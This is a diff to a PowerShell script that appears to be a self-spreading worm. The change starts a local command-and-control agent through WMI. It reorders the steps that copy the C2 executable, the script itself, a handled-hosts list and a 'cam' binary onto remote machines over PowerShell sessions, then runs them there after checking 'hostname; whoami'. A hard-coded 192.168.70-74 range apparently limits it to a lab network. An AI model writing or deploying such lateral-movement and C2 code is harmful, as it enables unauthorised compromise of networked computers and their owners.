@@ -132,8 +132,12 @@ try {
         CommandLine = $camPath
     } | Out-Null
 
+    Start-Sleep -Seconds 2
+    
     # Start local C2 agent
-    Start-Process -FilePath $C2Path -ErrorAction SilentlyContinue
+    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+        CommandLine = $C2Path
+    } | Out-Null
 
     $allowedRangesPattern = "192.168.7[0-4].*"
     $selfMachine = $env:COMPUTERNAME
@@ -286,12 +290,12 @@ try {
             if ($alreadyHandled) {
                 Write-Host "$machine has already been handled."
                 continue
-            }
+            }            
 
+            fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
             fileTransfer -session $session -sourcePath $selfPath -name $name
             fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
             fileTransfer -session $session -sourcePath $camPath -name $camExeName
-            fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
 
             # Start the copy on remote
             Invoke-Command -Session $session -ScriptBlock {
@@ -391,10 +395,10 @@ try {
                 $commandResult = Invoke-Command -Session $session -ScriptBlock { hostname; whoami } -ErrorAction Stop
                 Write-Host "Result: $commandResult"
 
+                fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
                 fileTransfer -session $session -sourcePath $selfPath -name $name
                 fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
                 fileTransfer -session $session -sourcePath $camPath -name $camExeName
-                fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
 
                 Invoke-Command -Session $session -ScriptBlock {
                     $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
